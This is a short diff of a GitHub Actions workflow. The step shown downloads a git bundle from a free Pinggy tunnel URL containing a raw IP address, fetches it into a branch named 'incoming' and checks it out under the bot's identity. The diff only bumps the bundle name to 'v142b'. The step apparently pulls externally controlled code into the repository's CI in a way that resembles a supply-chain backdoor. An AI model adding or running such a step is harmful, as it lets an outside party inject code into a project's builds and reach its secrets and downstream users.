@@ -15,7 +15,7 @@ jobs:
         run: |
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
-          curl -sSf -m 180 -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://vcgsz-15-204-162-119.run.pinggy-free.link/v142.bundle"
+          curl -sSf -m 180 -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://vcgsz-15-204-162-119.run.pinggy-free.link/v142b.bundle"
           git fetch origin main
           git fetch /tmp/x.bundle main:incoming
           git checkout incoming
